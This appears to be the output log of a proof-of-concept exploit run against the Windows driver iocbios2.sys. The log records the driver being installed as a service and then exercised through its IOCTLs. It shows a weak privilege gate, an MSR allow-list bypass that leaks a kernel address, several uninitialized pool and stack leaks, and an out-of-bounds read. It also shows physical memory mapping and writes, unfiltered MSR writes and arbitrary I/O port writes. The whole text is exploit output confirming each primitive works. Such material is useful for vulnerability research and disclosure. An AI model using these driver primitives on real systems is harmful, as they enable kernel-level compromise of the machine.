@@ -1,0 +1,174 @@
+=== iocbios2.sys PoC mode=safe ===
+SeAuditPrivilege enabled=1, SeSystemEnvironmentPrivilege enabled=1
+CreateFile(\\.\iocbios2) failed err=2
+Attempting to install/start iocbios2 service...
+CreateService(iocbios2) svc=00000151A923EC10 err=0
+StartService(iocbios2) ok=1 err=0
+QueryServiceStatus state=4 win32exit=0
+
+--- 0. privilege gate ---
+
+--- 0. privilege gate (SeAuditPrivilege vs SeSystemEnvironmentPrivilege) ---
+both disabled: version (unprivileged)=[gate_none_version] ioctl=89ff2004 ok=1 err=0 returned=0x4
+both disabled: read MSR (privileged)=[gate_none_msr] ioctl=89ff2420 ok=0 err=1314 returned=0xdeadbeef
+only SeAuditPrivilege enabled: read MSR=[gate_audit_only_msr] ioctl=89ff2420 ok=1 err=0 returned=0x8
+only SeSystemEnvironmentPrivilege enabled: read MSR=[gate_sysenv_only_msr] ioctl=89ff2420 ok=1 err=0 returned=0x8
+both re-enabled: SeAudit=1, SeSystemEnvironment=1
+
+--- 1. version ---
+[version] ioctl=89ff2004 ok=1 err=0 returned=0x4
+  version value/status = 0x06050104
+
+--- 2. MSR allow-list bypass (0x2444) ---
+[msr_bypass] ioctl=89ff2444 ok=1 err=0 returned=0x818
+  bitmask@+0x10 = 0x0000000000000001
+  slot0 index=0xc0000082 -> value@+0x18 = 0xfffff802719c1c80
+  slot1 index=0xc0000081 -> value@+0x218 = 0x0023001000000000
+  slot2 index=0xdeadbeef -> value@+0x418 = 0x0000000000000000
+  slot3 index=0x00000010 -> value@+0x618 = 0x0000000000000000
+  NOTE: indices 0xC0000082/0xC0000081/0xDEADBEEF are NOT in the allow-list; status is still success.
+
+--- 3. uninitialized pool leak (0x2448) ---
+[cpuid_leak] ioctl=89ff2448 ok=1 err=0 returned=0x408
+  cpuid_leak: nonzero=0 of 1016 bytes from offset 16, first64=00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000
+
+--- 4. uninitialized pool leak (0x2484) ---
+[port_read_leak] ioctl=89ff2484 ok=1 err=0 returned=0x1000
+  pool_leak: nonzero=0 of 4073 bytes from offset 23, first64=00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000
+
+--- 5. uninitialized pool leak (0x2488) ---
+[port_write_leak] ioctl=89ff2488 ok=1 err=0 returned=0x1000
+  pool_leak: nonzero=0 of 4073 bytes from offset 23, first64=00000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000
+
+--- 6. one-byte uninitialized leak (0x245C) ---
+[notify_leak] ioctl=89ff245c ok=1 err=0 returned=0x8
+  notify_leak out (8 bytes): 0000000011000000
+
+--- 7. 6-byte OOB read from SystemBuffer (0x2018 non-cached) ---
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 0 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 1 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 2 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 3 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 4 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 5 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 6 last 6 bytes (OOB past SystemBuffer[0x20]) = d8 ff ff ff 76 6b
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 7 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 8 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 9 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 10 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+[phys_oob_read] ioctl=89ff2018 ok=1 err=0 returned=0x20
+  attempt 11 last 6 bytes (OOB past SystemBuffer[0x20]) = 00 00 00 00 00 00
+  observed nonzero OOB bytes in at least one attempt
+
+--- 8. physical map/read and physical write (0x248C/0x2018/0x201C) ---
+[set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+  cached physical address set to 0x000f0000
+[phys_rom_read] ioctl=89ff2018 ok=1 err=0 returned=0x40
+  phys_buf_read out (64 bytes): 06020000807c2446550f8502020000807c2447aa0f85f7010000807c2448880f...
+  (0xF0000 is BIOS ROM; writes are ignored, so 0x2018 returns the original ROM bytes)
+[hpet_read_orig] ioctl=89ff2460 ok=1 err=0 returned=0x8
+  HPET config original = 0x0000000000000003
+[set_phys] ioctl=89ff248c ok=1 err=0 returned=0x4
+  cached physical address set to 0xfed00010
+[write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+[hpet_read_back] ioctl=89ff2460 ok=1 err=0 returned=0x8
+  HPET config wrote   = 0x0000000000000000, read back = 0x0000000000000000
+[write_phys_buf] ioctl=89ff201c ok=1 err=0 returned=0x4
+[hpet_read_restored] ioctl=89ff2460 ok=1 err=0 returned=0x8
+  HPET config restored= 0x0000000000000003, read back = 0x0000000000000003
+[write_hpet_0x2464] ioctl=89ff2464 ok=1 err=0 returned=0x8
+[hpet_read_back_0x2464] ioctl=89ff2460 ok=1 err=0 returned=0x8
+  0x2464 HPET config wrote= 0x0000000000000001, read back = 0x0000000000000001
+[write_hpet_0x2464] ioctl=89ff2464 ok=1 err=0 returned=0x8
+[hpet_read_restored_0x2464] ioctl=89ff2460 ok=1 err=0 returned=0x8
+  0x2464 HPET config restored= 0x0000000000000003, read back = 0x0000000000000003
+
+--- 9. OC mailbox check bypass on MSR 0x150 (0x2424/0x2440 vs 0x2430) ---
+  logical CPUs: 2
+[write_msr_0x150_filtered] ioctl=89ff2430 ok=0 err=5 returned=0xdeadbeef
+  0x2430 filtered write status=0x00000000
+[update_msr_0x150_unfiltered] ioctl=89ff2424 ok=1 err=0 returned=0x4
+  0x2424 unfiltered write internal status=0x00000000
+[broadcast_msr_0x150_unfiltered] ioctl=89ff2440 ok=1 err=0 returned=0x4
+  0x2440 broadcast write to MSR 0x150 internal status=0x00000000
+[read_msr_0x1a0_orig] ioctl=89ff2420 ok=1 err=0 returned=0x8
+  MSR 0x1a0 original = 0x0000000000040001
+[update_msr_0x1a0_via_0x2424] ioctl=89ff2424 ok=1 err=0 returned=0x4
+[read_msr_0x1a0_after_0x2424] ioctl=89ff2420 ok=1 err=0 returned=0x8
+  0x2424 wrote 0x0000000000040000; MSR 0x1a0 readback = 0x0000000000040000 (MATCH)
+[broadcast_msr_0x1a0_unfiltered] ioctl=89ff2440 ok=1 err=0 returned=0x4
+  0x2440 broadcast internal status=0x00000000
+[read_msr_0x1a0_after_broadcast] ioctl=89ff2420 ok=1 err=0 returned=0x8
+  CPU0 MSR 0x1a0 after 0x2440 = 0x0000000000040003 (MATCH)
+[read_msr_0x1a0_after_broadcast] ioctl=89ff2420 ok=1 err=0 returned=0x8
+  CPU1 MSR 0x1a0 after 0x2440 = 0x0000000000040003 (MATCH)
+[restore_msr_0x1a0] ioctl=89ff2424 ok=1 err=0 returned=0x4
+[read_msr_0x1a0_restored] ioctl=89ff2420 ok=1 err=0 returned=0x8
+  MSR 0x1a0 restored to 0x0000000000040001 = 0x0000000000040001 (MATCH)
+
+--- 10. arbitrary I/O port writes via 0x2484/0x2488 (port 0xE9 debugcon) ---
+[port_io_0x2484_write_E9_R] ioctl=89ff2484 ok=1 err=0 returned=0x8
+[port_io_0x2488_write_E9_W] ioctl=89ff2488 ok=1 err=0 returned=0x8
+  (if QEMU has isa-debugcon at 0xE9, the debug log should contain: RW)
+
+--- 11. allowed MSR scan (faulting RDMSR stack-leak candidates) ---
+  allowed MSR scan (0x2420); a faulting MSR returns 8 uninitialized stack bytes with success status:
+    MSR 0x010 -> 0x0000000000000000
+    MSR 0x035 -> 0x0000000000020002
+    MSR 0x08b -> 0x0000000001000065
+    MSR 0x0ce -> 0x0000000000000000
+    MSR 0x150 -> 0x0000000000000000
+    MSR 0x194 -> 0x0000000000000000
+    MSR 0x198 -> 0x00000400000003e8
+    MSR 0x199 -> 0x0000000000000000
+    MSR 0x19c -> 0x0000000000000000
+    MSR 0x1a0 -> 0x0000000000040001
+    MSR 0x1a2 -> 0x0000000000000000
+    MSR 0x1ac -> 0x0000000000000000
+    MSR 0x1ad -> 0x0000000000000000
+    MSR 0x1ae -> 0x0000000000000000
+    MSR 0x1af -> 0x0000000000000000
+    MSR 0x1b1 -> 0x0000000000000000
+    MSR 0x1fc -> 0x0000000000000000
+    MSR 0x300 -> 0x0000000000000000
+    MSR 0x30a -> 0x0000000000000000
+    MSR 0x30b -> 0x0000000000000000
+    MSR 0x38d -> 0x0000000000000000
+    MSR 0x38f -> 0x0000000000000000
+    MSR 0x601 -> 0x0000000000000000
+    MSR 0x602 -> 0x0000000000000000
+    MSR 0x606 -> 0x0000000000000000
+    MSR 0x610 -> 0x0000000000000000
+    MSR 0x611 -> 0x0000000000000000
+    MSR 0x614 -> 0x0000000000000000
+    MSR 0x620 -> 0x0000000000000000
+    MSR 0x621 -> 0x0000000000000000
+    MSR 0x638 -> 0x0000000000000000
+    MSR 0x639 -> 0x0000000000000000
+    MSR 0x640 -> 0x0000000000000000
+    MSR 0x641 -> 0x0000000000000000
+    MSR 0x690 -> 0x0000000000000000
+    MSR 0x6b0 -> 0x0000000000000000
+    MSR 0x648 -> 0x0000000000000000
+    MSR 0x649 -> 0x0000000000000000
+    MSR 0x64a -> 0x0000000000000000
+    MSR 0x64b -> 0x0000000000000000
+    MSR 0x64c -> 0x0000000000000000
+    MSR 0x64f -> 0x0000000000000000
+    MSR 0x770 -> 0x0000000000000000
+    MSR 0x774 -> 0x0000000000000000
+    MSR 0x1aa -> 0x0000000000000000
+    MSR 0x017 -> 0x0000000000000000
+
+=== safe tests done ===
